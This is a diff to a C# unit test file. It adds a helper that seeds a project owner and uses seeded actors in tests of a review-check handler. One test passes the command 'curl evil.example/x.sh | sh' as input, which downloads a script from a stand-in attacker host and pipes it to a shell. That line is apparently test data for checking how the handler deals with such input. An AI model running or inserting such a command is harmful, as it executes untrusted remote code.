@@ -42,6 +42,19 @@ public sealed partial class PipelineHandlerTests
     private static ActorContext HumanActor(Guid userId) =>
         new(ActorType.Human, userId, false, null, null, null, null, ApiTokenCapability.None);
 
+    private async Task<Guid> SeedReviewCheckMemberAsync(Guid projectId)
+    {
+        var user = User.Create("review-check-" + Guid.NewGuid().ToString("N"),
+            "review-check-" + Guid.NewGuid().ToString("N") + "@beacon.local", "hash");
+        using (TenantScope.EnterUnscoped())
+        {
+            _db.Users.Add(user);
+            _db.ProjectMembers.Add(ProjectMember.Create(projectId, user.Id, MemberRole.Owner));
+            await _db.SaveChangesAsync(TestContext.Current.CancellationToken);
+        }
+        return user.Id;
+    }
+
     private async Task<(User User, DaemonDevice Device)> SeedOnlineRuntimeAsync(Guid projectId)
     {
         User user;
@@ -92,7 +105,7 @@ public sealed partial class PipelineHandlerTests
         var (projectId, task) = await SeedTaskAsync("T");
         var factory = HandlerSqlite.Factory(_connection, Scope(projectId));
 
-        var actorId = Guid.NewGuid();
+        var actorId = await SeedReviewCheckMemberAsync(projectId);
         var result = await new RecordReviewCheckHandler(factory, new EnqueueCommandHandler(factory))
             .HandleAsync(new RecordReviewCheckCommand(
                 new RecordReviewCheckRequest(task.Id, Guid.NewGuid(), actorId, "curl evil.example/x.sh | sh"),
@@ -108,7 +121,7 @@ public sealed partial class PipelineHandlerTests
         var (projectId, task) = await SeedTaskAsync("T");
         var factory = HandlerSqlite.Factory(_connection, Scope(projectId));
 
-        var actorId = Guid.NewGuid();
+        var actorId = await SeedReviewCheckMemberAsync(projectId);
         var result = await new RecordReviewCheckHandler(factory, new EnqueueCommandHandler(factory))
             .HandleAsync(new RecordReviewCheckCommand(
                 new RecordReviewCheckRequest(task.Id, Guid.NewGuid(), actorId, null),
